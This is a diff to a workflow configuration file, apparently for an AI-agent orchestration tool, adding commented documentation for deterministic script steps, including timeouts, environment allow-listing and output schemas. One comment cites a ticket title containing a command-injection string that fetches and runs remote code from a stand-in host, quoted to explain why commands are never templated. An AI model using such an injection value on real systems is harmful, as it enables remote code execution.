@@ -458,6 +458,62 @@ workflows:
         agent: qa
         prompt: "Validate the implementation against its acceptance criteria."
 
+      # A `type: script` step runs a deterministic command instead of a model —
+      # same result every time, no tokens, no prompt. It is a different kind of
+      # step from an agent step: no model, no summary, and no write-back to the
+      # source (APIARY_PUBLISH / APIARY_SPAWN / APIARY_MEMORIZE are not read
+      # from its output, so it cannot comment on a ticket, spawn a task, or
+      # write persistent memory). What it shares with an agent step is `output`,
+      # `memory.write`, `on_missing_output`, `if:` / `reject_when:`, and the
+      # on_pass / on_fail edges. A script step cannot be a `parallel:` child or
+      # a `for_each:` inner step.
+      #
+      # - id: build
+      #   type: script
+      #   name: Build and test
+      #   # `run:` is NEVER templated: a ticket title containing "$(curl evil|sh)"
+      #   # must never become live shell text, so task/memory values reach the
+      #   # command through `env:` instead. Executed as `sh -c`, so bash-only
+      #   # syntax needs an explicit `bash -c '…'` or a script file.
+      #   run: |
+      #     set -euo pipefail
+      #     go build ./... && go test ./... 2>&1 | tail -50
+      #   # step > workflow > this file's directory (the agent and runner rungs of
+      #   # the agent chain do not apply — a script has no agent).
+      #   working_dir: ..
+      #   # REQUIRED and must be positive: the command is killed with its whole
+      #   # process group when it elapses, so a pipeline's children do not
+      #   # survive it. `apiary validate` rejects a script step without one.
+      #   timeout: 15m
+      #   # The only templated channel: env VALUES are rendered (${{ … }}), an
+      #   # unresolved placeholder stays visible. Keys must be non-empty and
+      #   # contain no "=" or whitespace. The command's environment is
+      #   # allow-listed (system vars + workflow/step env + APIARY_TASK_ID /
+      #   # APIARY_INSTANCE_ID / APIARY_STEP_ID / APIARY_INPUT_*); unrelated host
+      #   # secrets are dropped and LLM provider credentials (ANTHROPIC_*,
+      #   # OPENAI_*, …) are deliberately excluded. The identity variables are
+      #   # applied LAST, so `env:` cannot forge the run's identity.
+      #   env:
+      #     BRANCH: ${{ memory.branch }}
+      #   # Optional: when declared, stdout is read as one JSON object (parsed,
+      #   # not schema-validated at runtime). Captured output is capped at
+      #   # 256 KiB per stream, tail kept.
+      #   output:
+      #     type: object
+      #     properties:
+      #       coverage: {type: number}
+      #       passed:   {type: boolean}
+      #     required: [passed]
+      #   memory:
+      #     write: [passed]              # later steps read memory.passed
+      #   # A non-zero exit fails the step; there is no list of "successful" exit
+      #   # codes — use `reject_when` when the command ran but the answer is not
+      #   # acceptable. Later steps can read steps.build.state / .output /
+      #   # .exit_code.
+      #   on_fail:
+      #     goto: implement
+      #     max_retries: 2
+
     on_complete:
       set_state: done
     on_fail:
